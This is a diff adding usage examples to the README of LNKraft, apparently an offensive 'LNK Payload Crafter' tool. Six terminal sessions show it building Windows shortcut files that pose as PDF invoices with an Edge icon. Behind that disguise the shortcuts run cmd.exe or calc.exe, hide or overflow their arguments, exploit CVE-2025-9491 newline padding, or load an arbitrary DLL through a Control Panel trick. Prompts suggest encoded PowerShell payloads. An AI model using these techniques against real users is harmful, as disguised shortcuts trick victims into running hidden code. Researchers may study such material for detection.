@@ -38,6 +38,68 @@ StringData       → arguments, icon path
 ExtraData        → fake display path (ANSI + UTF-16LE)
 ```
 
+
+Example :
+
+```csharp
+┌──(kali㉿kali)-[~/Desktop/LNKraft-main/source]
+└─$ python3 LNKraft.py         
+
+    __    _   ____ __            ______
+   / /   / | / / //_/_________ _/ __/ /_
+  / /   /  |/ / ,<  / ___/ __ `/ /_/ __/
+ / /___/ /|  / /| |/ /  / /_/ / __/ /_
+/_____/_/ |_/_/ |_/_/   \__,_/_/  \__/
+
+      LNK Payload Crafter
+      Developed by Maverick | Inspired by NorthSec 2026
+
+  Select LNK type:
+
+  [1] Spoof EXE / Show Args / Enable Target
+      Spoof the displayed exe, args remain visible in Properties, target field enabled
+
+  [2] Real EXE / Hide Args / Disable Target
+      Real exe shown, args fully hidden, target field disabled
+
+  [3] Spoof EXE / Overflow Args / Disable Target
+      Spoof exe, visually overflow args, target field disabled [NOT for Win11 24H2+]
+
+  [4] Spoof EXE / Hide Args / Disable Target
+      Spoof exe, fully hide args, target field disabled
+
+  [5] CVE-2025-9491
+      CVE-2025-9491, newline padding hides args, only exe shown in Properties
+
+  [6] Spoof EXE / RunDLL / Disable Target
+      Load arbitrary DLL via Control Panel trick, target field disabled
+
+  Choice [1-6] : 1
+
+  Configuring: Spoof EXE / Show Args / Enable Target
+
+  Target executable (e.g. C:\Windows\System32\cmd.exe) : C:\Windows\System32\cmd.exe
+  Command-line arguments (/c powershell -enc <base64>) [optional] : /c ping 127.0.0.1
+  Fake displayed path (e.g. C:\Users\Public\invoice.pdf) : C:\Users\Public\invoice.pdf    
+  Working directory (e.g. C:\Windows\System32) [optional] : 
+
+  Icon settings
+
+  Icon path (.exe or .ico) [%PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe] [optional] : %PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe
+  Output filename (e.g. invoice.lnk) [shortcut.lnk] : invoice.lnk
+
+  LNK structure preview:
+  ShellLinkHeader         LinkFlags 0x000002E1: HasLinkTargetIDList, HasArguments, HasIconLocation, IsUnicode, HasExpString
+  LinkTargetIDList        C:\Windows\System32\cmd.exe
+  LinkInfo                (none)
+  StringData/Args         /c ping 127.0.0.1
+  ExtraData/Fake          "C:\Users\Public\invoice.pdf"
+
+  Generate LNK? [Y/n] : Y
+
+  [+] LNK generated: /home/kali/Desktop/LNKraft-main/source/invoice.lnk
+  [+] Size: 1164 bytes
+```
 ---
 
 ### 2  Real EXE / Hide Args / Disable Target
@@ -50,6 +112,65 @@ ShellLinkHeader  → HasLinkTargetIDList | HasWorkingDir | HasArguments | HasIco
 LinkTargetIDList → real target path
 StringData       → working dir, arguments, icon path
 ExtraData        → zeroed (260-byte ANSI + 520-byte UTF-16LE)
+```
+Example :
+
+```csharp
+┌──(kali㉿kali)-[~/Desktop/LNKraft-main/source]
+└─$ python3 LNKraft.py
+
+    __    _   ____ __            ______
+   / /   / | / / //_/_________ _/ __/ /_
+  / /   /  |/ / ,<  / ___/ __ `/ /_/ __/
+ / /___/ /|  / /| |/ /  / /_/ / __/ /_
+/_____/_/ |_/_/ |_/_/   \__,_/_/  \__/
+
+      LNK Payload Crafter
+      Developed by Maverick | Inspired by NorthSec 2026
+
+  Select LNK type:
+
+  [1] Spoof EXE / Show Args / Enable Target
+      Spoof the displayed exe, args remain visible in Properties, target field enabled
+
+  [2] Real EXE / Hide Args / Disable Target
+      Real exe shown, args fully hidden, target field disabled
+
+  [3] Spoof EXE / Overflow Args / Disable Target
+      Spoof exe, visually overflow args, target field disabled [NOT for Win11 24H2+]
+
+  [4] Spoof EXE / Hide Args / Disable Target
+      Spoof exe, fully hide args, target field disabled
+
+  [5] CVE-2025-9491
+      CVE-2025-9491, newline padding hides args, only exe shown in Properties
+
+  [6] Spoof EXE / RunDLL / Disable Target
+      Load arbitrary DLL via Control Panel trick, target field disabled
+
+  Choice [1-6] : 2
+
+  Configuring: Real EXE / Hide Args / Disable Target
+
+  Target executable (e.g. C:\Windows\System32\cmd.exe) : C:\Windows\System32\calc.exe
+  Working directory (e.g. C:\Windows\System32) [optional] : C:\Users\akchh\Desktop
+
+  Icon settings
+
+  Icon path (.exe or .ico) [%PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe] [optional] : %PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe
+  Output filename (e.g. invoice.lnk) [shortcut.lnk] : new_invoice.lnk
+
+  LNK structure preview:
+  ShellLinkHeader         LinkFlags 0x000002B3: HasLinkTargetIDList, HasWorkingDir, HasArguments, HasIconLocation, IsUnicode, HasExpString
+  LinkTargetIDList        C:\Windows\System32\calc.exe
+  LinkInfo                (none)
+  StringData/Args         (none)
+  ExtraData/Fake          (null)
+
+  Generate LNK? [Y/n] : Y
+
+  [+] LNK generated: /home/kali/Desktop/LNKraft-main/source/new_invoice.lnk
+  [+] Size: 1176 bytes
 ```
 
 ---
@@ -68,6 +189,69 @@ LinkInfo         → CommonNetworkRelativeLink → real target
 StringData       → arguments, icon path
 ExtraData        → fake display path (ANSI + UTF-16LE)
 ```
+Example :
+
+```csharp
+┌──(kali㉿kali)-[~/Desktop/LNKraft-main/source]
+└─$ python3 LNKraft.py
+
+    __    _   ____ __            ______
+   / /   / | / / //_/_________ _/ __/ /_
+  / /   /  |/ / ,<  / ___/ __ `/ /_/ __/
+ / /___/ /|  / /| |/ /  / /_/ / __/ /_
+/_____/_/ |_/_/ |_/_/   \__,_/_/  \__/
+
+      LNK Payload Crafter
+      Developed by Maverick | Inspired by NorthSec 2026
+
+  Select LNK type:
+
+  [1] Spoof EXE / Show Args / Enable Target
+      Spoof the displayed exe, args remain visible in Properties, target field enabled
+
+  [2] Real EXE / Hide Args / Disable Target
+      Real exe shown, args fully hidden, target field disabled
+
+  [3] Spoof EXE / Overflow Args / Disable Target
+      Spoof exe, visually overflow args, target field disabled [NOT for Win11 24H2+]
+
+  [4] Spoof EXE / Hide Args / Disable Target
+      Spoof exe, fully hide args, target field disabled
+
+  [5] CVE-2025-9491
+      CVE-2025-9491, newline padding hides args, only exe shown in Properties
+
+  [6] Spoof EXE / RunDLL / Disable Target
+      Load arbitrary DLL via Control Panel trick, target field disabled
+
+  Choice [1-6] : 3
+
+  Configuring: Spoof EXE / Overflow Args / Disable Target
+
+  Target executable (e.g. C:\Windows\System32\cmd.exe) : C:\Windows\System32\calc.exe
+  Command-line arguments (/c powershell -enc <base64>) [optional] : 
+  Fake displayed path (e.g. C:\Users\Public\invoice.pdf) : C:\Users\Public\new_gen.pdf
+  Working directory (e.g. C:\Windows\System32) [optional] : C:\Users\akchh\Desktop 
+
+  Icon settings
+
+  Icon path (.exe or .ico) [%PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe] [optional] : %PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe
+  Output filename (e.g. invoice.lnk) [shortcut.lnk] : shortcut.lnk
+
+  [!] Overflow method does NOT work on Windows 11 24H2 and later
+
+  LNK structure preview:
+  ShellLinkHeader         LinkFlags 0x000002E3: HasLinkTargetIDList, HasLinkInfo, HasArguments, HasIconLocation, IsUnicode, HasExpString
+  LinkTargetIDList        C:\Windows\System32\calc.exe
+  LinkInfo                CommonNetworkRelativeLink
+  StringData/Args         (none)
+  ExtraData/Fake          "C:\Users\Public\new_gen.pdf"
+
+  Generate LNK? [Y/n] : Y
+
+  [+] LNK generated: /home/kali/Desktop/LNKraft-main/source/shortcut.lnk
+  [+] Size: 3174 bytes
+```
 
 ---
 
@@ -81,6 +265,67 @@ ShellLinkHeader  → HasLinkTargetIDList | HasArguments | HasIconLocation | HasE
 LinkTargetIDList → fake path
 StringData       → working dir, arguments, icon path (ANSI-encoded)
 ExtraData        → real target (ANSI slot only, UTF-16LE empty)
+```
+Example :
+
+```csharp
+┌──(kali㉿kali)-[~/Desktop/LNKraft-main/source]
+└─$ python3 LNKraft.py   
+
+    __    _   ____ __            ______
+   / /   / | / / //_/_________ _/ __/ /_
+  / /   /  |/ / ,<  / ___/ __ `/ /_/ __/
+ / /___/ /|  / /| |/ /  / /_/ / __/ /_
+/_____/_/ |_/_/ |_/_/   \__,_/_/  \__/
+
+      LNK Payload Crafter
+      Developed by Maverick | Inspired by NorthSec 2026
+
+  Select LNK type:
+
+  [1] Spoof EXE / Show Args / Enable Target
+      Spoof the displayed exe, args remain visible in Properties, target field enabled
+
+  [2] Real EXE / Hide Args / Disable Target
+      Real exe shown, args fully hidden, target field disabled
+
+  [3] Spoof EXE / Overflow Args / Disable Target
+      Spoof exe, visually overflow args, target field disabled [NOT for Win11 24H2+]
+
+  [4] Spoof EXE / Hide Args / Disable Target
+      Spoof exe, fully hide args, target field disabled
+
+  [5] CVE-2025-9491
+      CVE-2025-9491, newline padding hides args, only exe shown in Properties
+
+  [6] Spoof EXE / RunDLL / Disable Target
+      Load arbitrary DLL via Control Panel trick, target field disabled
+
+  Choice [1-6] : 4
+
+  Configuring: Spoof EXE / Hide Args / Disable Target
+
+  Target executable (e.g. C:\Windows\System32\cmd.exe) : C:\Windows\System32\calc.exe
+  Command-line arguments (/c powershell -enc <base64>) [optional] : 
+  Fake displayed path (e.g. C:\Users\Public\invoice.pdf) : C:\Users\akchh\Desktop\target.pdf
+  Working directory (e.g. C:\Windows\System32) [optional] : C:\Users\akchh\Desktop 
+
+  Icon settings
+
+  Icon path (.exe or .ico) [%PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe] [optional] : %PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe
+  Output filename (e.g. invoice.lnk) [shortcut.lnk] : new_shortcut.lnk
+
+  LNK structure preview:
+  ShellLinkHeader         LinkFlags 0x000002C1: HasLinkTargetIDList, HasArguments, HasIconLocation, HasExpString
+  LinkTargetIDList        C:\Windows\System32\calc.exe
+  LinkInfo                (none)
+  StringData/Args         (none)
+  ExtraData/Fake          "C:\Users\akchh\Desktop\target.pdf"
+
+  Generate LNK? [Y/n] : Y
+
+  [+] LNK generated: /home/kali/Desktop/LNKraft-main/source/new_shortcut.lnk
+  [+] Size: 1121 bytes
 ```
 
 ---
@@ -96,6 +341,66 @@ ShellLinkHeader  → HasArguments | HasIconLocation | HasExpString
 StringData       → 256-byte \x0A\x0D padding + real command, icon path (ANSI-encoded)
 ExtraData        → real target path (ANSI + UTF-16LE)
 ```
+Example :
+
+```csharp
+┌──(kali㉿kali)-[~/Desktop/LNKraft-main/source]
+└─$ python3 LNKraft.py
+
+    __    _   ____ __            ______
+   / /   / | / / //_/_________ _/ __/ /_
+  / /   /  |/ / ,<  / ___/ __ `/ /_/ __/
+ / /___/ /|  / /| |/ /  / /_/ / __/ /_
+/_____/_/ |_/_/ |_/_/   \__,_/_/  \__/
+
+      LNK Payload Crafter
+      Developed by Maverick | Inspired by NorthSec 2026
+
+  Select LNK type:
+
+  [1] Spoof EXE / Show Args / Enable Target
+      Spoof the displayed exe, args remain visible in Properties, target field enabled
+
+  [2] Real EXE / Hide Args / Disable Target
+      Real exe shown, args fully hidden, target field disabled
+
+  [3] Spoof EXE / Overflow Args / Disable Target
+      Spoof exe, visually overflow args, target field disabled [NOT for Win11 24H2+]
+
+  [4] Spoof EXE / Hide Args / Disable Target
+      Spoof exe, fully hide args, target field disabled
+
+  [5] CVE-2025-9491
+      CVE-2025-9491, newline padding hides args, only exe shown in Properties
+
+  [6] Spoof EXE / RunDLL / Disable Target
+      Load arbitrary DLL via Control Panel trick, target field disabled
+
+  Choice [1-6] : 5
+
+  Configuring: CVE-2025-9491
+
+  Target executable (e.g. C:\Windows\System32\cmd.exe) : C:\Windows\System32\cmd.exe
+  Command-line arguments (/c powershell -enc <base64>) : /c echo you've been fooled ; ping 127.0.0.1
+  Working directory (e.g. C:\Windows\System32) [optional] : C:\Users\akchh\Desktop
+
+  Icon settings
+
+  Icon path (.exe or .ico) [%PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe] [optional] : %PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe
+  Output filename (e.g. invoice.lnk) [shortcut.lnk] : new_gen_invoice.lnk
+
+  LNK structure preview:
+  ShellLinkHeader         LinkFlags 0x00000260: HasArguments, HasIconLocation, HasExpString
+  LinkTargetIDList        (none)
+  LinkInfo                (none)
+  StringData/Args         /c echo you've been fooled ; ping 127.0.0.1
+  ExtraData/Fake          (null)
+
+  Generate LNK? [Y/n] : Y
+
+  [+] LNK generated: /home/kali/Desktop/LNKraft-main/source/new_gen_invoice.lnk
+  [+] Size: 1228 bytes
+```
 
 ---
 
@@ -108,6 +413,67 @@ Uses the Control Panel IDList structure. The third ItemID carries a CPL-style en
 ShellLinkHeader  → HasLinkTargetIDList | HasIconLocation | EnableTargetMetadata
 LinkTargetIDList → CONTROL_PANEL ItemID + CPL descriptor ItemID + payload ItemID (UTF-16LE DLL path)
 StringData       → icon path (ANSI-encoded)
+```
+Example :
+
+```csharp
+┌──(kali㉿kali)-[~/Desktop/LNKraft-main/source]
+└─$ python3 LNKraft.py
+
+    __    _   ____ __            ______
+   / /   / | / / //_/_________ _/ __/ /_
+  / /   /  |/ / ,<  / ___/ __ `/ /_/ __/
+ / /___/ /|  / /| |/ /  / /_/ / __/ /_
+/_____/_/ |_/_/ |_/_/   \__,_/_/  \__/
+
+      LNK Payload Crafter
+      Developed by Maverick | Inspired by NorthSec 2026
+
+  Select LNK type:
+
+  [1] Spoof EXE / Show Args / Enable Target
+      Spoof the displayed exe, args remain visible in Properties, target field enabled
+
+  [2] Real EXE / Hide Args / Disable Target
+      Real exe shown, args fully hidden, target field disabled
+
+  [3] Spoof EXE / Overflow Args / Disable Target
+      Spoof exe, visually overflow args, target field disabled [NOT for Win11 24H2+]
+
+  [4] Spoof EXE / Hide Args / Disable Target
+      Spoof exe, fully hide args, target field disabled
+
+  [5] CVE-2025-9491
+      CVE-2025-9491, newline padding hides args, only exe shown in Properties
+
+  [6] Spoof EXE / RunDLL / Disable Target
+      Load arbitrary DLL via Control Panel trick, target field disabled
+
+  Choice [1-6] : 6
+
+  Configuring: Spoof EXE / RunDLL / Disable Target
+
+  Target DLL path (e.g. C:\Windows\Temp\payload.dll) : C:\Windows\System32\MessagingService.dll
+  Command-line arguments [optional] : 
+  Fake displayed path (e.g. C:\Users\Public\invoice.pdf) : C:\Users\akchh\Desktop\inv.pdf
+  Working directory (e.g. C:\Windows\System32) [optional] : C:\Users\akchh\Desktop
+
+  Icon settings
+
+  Icon path (.exe or .ico) [%PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe] [optional] : %PROGRAMFILES(x86)%\Microsoft\Edge\Application\msedge.exe
+  Output filename (e.g. invoice.lnk) [shortcut.lnk] : inv_new1.lnk
+
+  LNK structure preview:
+  ShellLinkHeader         LinkFlags 0x000800C1: HasLinkTargetIDList, HasIconLocation, EnableTargetMetadata
+  LinkTargetIDList        C:\Windows\System32\MessagingService.dll
+  LinkInfo                (none)
+  StringData/Args         (none)
+  ExtraData/Fake          "C:\Users\akchh\Desktop\inv.pdf"
+
+  Generate LNK? [Y/n] : Y
+
+  [+] LNK generated: /home/kali/Desktop/LNKraft-main/source/inv_new1.lnk
+  [+] Size: 341 bytes
 ```
 
 ---
